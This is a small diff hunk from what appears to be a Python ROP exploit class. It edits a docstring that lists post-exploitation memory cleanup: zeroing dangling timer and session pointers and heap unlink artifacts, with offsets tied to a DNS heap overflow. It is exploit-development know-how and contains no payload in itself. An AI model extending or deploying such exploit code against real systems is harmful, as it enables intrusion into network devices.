@@ -278,9 +278,8 @@ class Rop:
           - timer_mgr_head (N+0x65230): zeroed (dangling timer chain)
           - data_start (N+0x49160): restored to N+0x49170
           - session_list_head (N+0x65218,0x65220): zeroed (dangling fake session)
-          - BSS unlink artifacts (N+0x50008,0x50010): zeroed
-          - NetPool free list (pool+0x10,0x18): zeroed (DNS overflow inserted
-            fake chunk into free list → corrupts allocator → libssl2 OOM)"""
+          - BSS unlink artifacts (N+0x50008,0x50010): zeroed (FreeChunk
+            unlink writes fd/bk to these benign BSS addresses)"""
         N = self.N
         LOAD = self.LC + LC_LOAD_RDI
         tmr = N_OFF_TMR6
